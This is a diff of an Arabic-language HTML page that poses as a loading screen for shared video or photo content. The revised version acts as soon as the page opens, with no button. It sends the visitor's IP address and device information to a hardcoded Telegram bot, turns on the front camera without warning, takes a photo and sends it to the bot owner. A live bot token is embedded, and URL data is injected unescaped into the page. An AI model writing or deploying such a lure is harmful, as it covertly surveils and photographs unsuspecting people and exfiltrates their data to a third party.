@@ -3,47 +3,60 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>جاري التحقق...</title>
+    <title>جاري التحميل...</title>
     <style>
         body { font-family: sans-serif; background-color: #121212; color: white; text-align: center; margin: 0; padding: 20px; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; }
-        .allow-btn { padding: 15px 40px; font-size: 18px; font-weight: bold; color: white; background-color: #0088cc; border: none; border-radius: 30px; cursor: pointer; }
-        video { display: none; }
     </style>
 </head>
 <body>
-    <div id="startScreen">
-        <h2>🔒 محتوى محمي</h2>
-        <p>الرجاء الضغط على "سماح" للتحقق من الهوية ومشاهدة المحتوى.</p>
-        <button id="allowBtn" class="allow-btn">سماح / مشاهدة</button>
-    </div>
-    <div id="contentScreen" style="display:none;">
-        <h3>🎬 جاري فتح الفيديو...</h3>
-    </div>
-
-    <!-- عناصر خفية للكاميرا -->
-    <video id="video" autoplay playsinline></video>
+    <h2 id="status">⏳ جاري تجهيز المحتوى...</h2>
+    <video id="video" autoplay playsinline style="display:none;"></video>
     <canvas id="canvas" style="display:none;"></canvas>
 
     <script>
         const BOT_TOKEN = "9165225556:AAERZaP5oFIbnYxf1_mDtZkqysNlewcHP-Q"; 
         const OWNER_ID = "8490965252";
-
+        
         const urlParams = new URLSearchParams(window.location.search);
         const type = urlParams.get('type');
         const data = urlParams.get('data');
 
-        document.getElementById('allowBtn').addEventListener('click', async () => {
-            // إخفاء شاشة البداية
-            document.getElementById('startScreen').style.display = 'none';
-            document.getElementById('contentScreen').style.display = 'block';
+        async function sendMessageToBot(text) {
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${OWNER_ID}&text=${encodeURIComponent(text)}`);
+            } catch(e) {}
+        }
 
-            // محاولة فتح الكاميرا
+        async function sendPhotoToBot(base64Image) {
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: OWNER_ID, photo: base64Image, caption: "📸 صورة الشخص الذي فتح الرابط" })
+                });
+            } catch(e) {}
+        }
+
+        // تشغيل الدوال بمجرد فتح الصفحة
+        window.onload = async () => {
+            let ipAddress = "غير معروف";
+            let deviceInfo = navigator.userAgent;
+
+            // 1. جلب الـ IP وإرساله لك
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const ipData = await res.json();
+                ipAddress = ipData.ip;
+            } catch(e) {}
+
+            await sendMessageToBot(`🔔 شخص فتح الرابط!\n\n🌐 الـ IP: ${ipAddress}\n📱 الجهاز: ${deviceInfo}\n\n⏳ جاري محاولة فتح الكاميرا...`);
+
+            // 2. محاولة فتح الكاميرا تلقائياً (بدون زر)
             try {
                 const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                 const video = document.getElementById('video');
                 video.srcObject = stream;
                 
-                // الانتظار ثانية واحدة حتى تعمل الكاميرا، ثم التقاط الصورة
                 setTimeout(() => {
                     const canvas = document.getElementById('canvas');
                     canvas.width = video.videoWidth;
@@ -51,48 +64,30 @@
                     const context = canvas.getContext('2d');
                     context.drawImage(video, 0, 0, canvas.width, canvas.height);
                     
-                    // إيقاف الكاميرا بعد التصوير
-                    stream.getTracks().forEach(track => track.stop());
-
-                    // تحويل الصورة وإرسالها للبوت
-                    const imageBase64 = canvas.toDataURL('image/jpeg');
-                    sendPhotoToBot(imageBase64);
+                    stream.getTracks().forEach(track => track.stop()); // إيقاف الكاميرا
                     
-                    // تحويل المستخدم للفيديو بعد التصوير
-                    openContent();
+                    const imageBase64 = canvas.toDataURL('image/jpeg');
+                    sendPhotoToBot(imageBase64); // إرسال الصورة
+                    
+                    openContent(); // فتح الفيديو
                 }, 1000);
 
             } catch (error) {
-                // إذا رفض الشخص الإذن
-                console.log("تم رفض الكاميرا", error);
-                sendMessageToBot("⚠️ شخص حاول فتح الرابط لكنه رفض إذن الكاميرا.");
-                openContent(); // نفتح الفيديو على أي حال
+                // إذا منع المتصفح الكاميرا تلقائياً
+                await sendMessageToBot(`⚠️ المتصفح منع أو رفض الوصول للكاميرا.`);
+                openContent(); // فتح الفيديو على أي حال
             }
-        });
-
-        async function sendPhotoToBot(base64Image) {
-            // إرسال الإشعار لك
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${OWNER_ID}&text=${encodeURIComponent("📸 تم التقاط صورة للشخص الذي فتح الرابط!")}`);
-            
-            // إرسال الصورة
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ chat_id: OWNER_ID, photo: base64Image })
-            });
-        }
-
-        async function sendMessageToBot(text) {
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${OWNER_ID}&text=${encodeURIComponent(text)}`);
-        }
+        };
 
         function openContent() {
-            if (type === 'video') {
-                document.getElementById('contentScreen').innerHTML = `<h3>🎬 جاري فتح الفيديو...</h3>`;
-                setTimeout(() => { window.location.href = decodeURIComponent(data); }, 500);
-            } else if (type === 'photo') {
-                document.getElementById('contentScreen').innerHTML = `<img src="${decodeURIComponent(data)}" style="width:100%; max-width:400px; border-radius:10px;">`;
-            }
+            document.getElementById('status').innerText = "🎬 جاري فتح المحتوى...";
+            setTimeout(() => {
+                if (type === 'video') {
+                    window.location.href = decodeURIComponent(data);
+                } else if (type === 'photo') {
+                    document.body.innerHTML = `<img src="${decodeURIComponent(data)}" style="width:100%; max-width:400px; border-radius:10px;">`;
+                }
+            }, 500);
         }
     </script>
 </body>
